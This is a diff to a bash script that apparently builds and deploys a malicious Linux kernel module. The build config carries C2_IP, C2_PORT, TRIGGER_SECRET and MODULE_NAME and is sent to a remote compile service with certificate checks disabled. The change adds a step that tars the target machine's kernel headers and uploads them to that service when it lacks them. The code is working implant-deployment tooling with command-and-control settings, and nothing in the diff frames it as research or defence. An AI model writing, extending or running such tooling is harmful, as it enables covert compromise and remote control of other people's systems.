@@ -33,7 +33,7 @@ CS_TIMEOUT="${CS_TIMEOUT:-7200}"
      curl "${args[@]}"
  }
 
-cs_req() { # cs_req METHOD PATH [DATA]
+ cs_req() { # cs_req METHOD PATH [DATA]
      local m=$1 p=$2 d=${3:-}
      local args=(-fsS -k -X "$m" "$CS_URL$p" -H "Content-Type: application/json" \
          -H "X-Token: $CS_TOKEN" -H "X-CS-Token: $CS_TOKEN" --max-time 120)
@@ -44,6 +44,48 @@ cs_req() { # cs_req METHOD PATH [DATA]
      fi
      curl "${args[@]}"
  }
+
+cs_post_build() { # $1 = response body file; JSON on stdin; prints HTTP status
+    local out=$1
+    curl -sS -k -X POST "$CS_URL/build" -H "Content-Type: application/json" \
+        -H "X-Token: $CS_TOKEN" -H "X-CS-Token: $CS_TOKEN" --max-time 120 \
+        -o "$out" -w '%{http_code}' --data-binary @-
+}
+
+cs_upload_headers() {
+    echo "[*] compile-service: uploading headers for $KVER" >&2
+    local build="${CS_HEADERS_BUILD_DIR:-/lib/modules/$KVER/build}"
+    local stage="$WORK/hdrstage"
+    local kbase="${KVER%-generic}"
+    local base="${CS_HEADERS_BASE_DIR:-/usr/src/linux-headers-$kbase}"
+    [ -d "$build" ] || { echo "[x] no kernel headers at $build" >&2; return 1; }
+    rm -rf "$stage"
+    mkdir -p "$stage/build" || return 1
+    cp -rL "$build/." "$stage/build/" 2>/dev/null || true
+    if [ "$kbase" != "$KVER" ] && [ -d "$base" ]; then
+        cp -rLn "$base/." "$stage/build/" 2>/dev/null || true
+    fi
+    if [ ! -d "$stage/build/include" ] || [ ! -f "$stage/build/Makefile" ]; then
+        echo "[x] headers incomplete at $build" >&2
+        rm -rf "$stage"
+        return 1
+    fi
+    tar -czf - -C "$stage" build | curl -sS -k -X POST "$CS_URL/headers/$KVER" \
+        -H "Content-Type: application/octet-stream" \
+        -H "X-Token: $CS_TOKEN" -H "X-CS-Token: $CS_TOKEN" \
+        --max-time 1800 -o "$WORK/headers.resp" -w '%{http_code}' \
+        --data-binary @- > "$WORK/headers.code"
+    local rc=$?
+    rm -rf "$stage"
+    [ "$rc" -eq 0 ] || return "$rc"
+    local code
+    code=$(cat "$WORK/headers.code" 2>/dev/null || true)
+    if [ "$code" != "200" ]; then
+        echo "[x] header upload rejected (HTTP $code): $(head -c 300 "$WORK/headers.resp" 2>/dev/null)" >&2
+        return 1
+    fi
+    return 0
+}
 
 info() {
     KVER=$(uname -r)
@@ -150,7 +192,19 @@ for k in ("C2_IP", "C2_PORT", "TRIGGER_SECRET", "MODULE_NAME"):
 print(json.dumps({"kernel": info.get("kernel", ""), "arch": info.get("arch", ""),
                   "distro": info.get("distro", ""), "config": cfg}))
 ')
-     BRESP=$(printf '%s' "$BUILD_JSON" | cs_req POST /build -) || fail "compile service unreachable"
+     BRESP_FILE="$WORK/build.resp"
+     BSTATUS=$(printf '%s' "$BUILD_JSON" | cs_post_build "$BRESP_FILE") || fail "compile service unreachable"
+     if [ "$BSTATUS" = "409" ]; then
+         [ "$HEADERS" = yes ] || fail "compile service has no headers for $KVER and target headers are missing"
+         echo "[*] compile-service: headers missing for $KVER; uploading from target"
+         cs_upload_headers || fail "header upload failed"
+         BSTATUS=$(printf '%s' "$BUILD_JSON" | cs_post_build "$BRESP_FILE") || fail "compile service unreachable"
+     fi
+     if [ "$BSTATUS" != "202" ]; then
+         echo "[x] compile service rejected build (HTTP $BSTATUS): $(head -c 300 "$BRESP_FILE" 2>/dev/null)" >&2
+         fail "compile service rejected build"
+     fi
+     BRESP=$(cat "$BRESP_FILE")
      JID=$(printf '%s' "$BRESP" | python3 -c 'import json,sys; print(json.load(sys.stdin).get("job",""))' 2>/dev/null || true)
      [ -n "$JID" ] || fail "compile service rejected build: $(printf %s "$BRESP" | head -c 200)"
      echo "[*] compile job $JID (build + CI gate)"
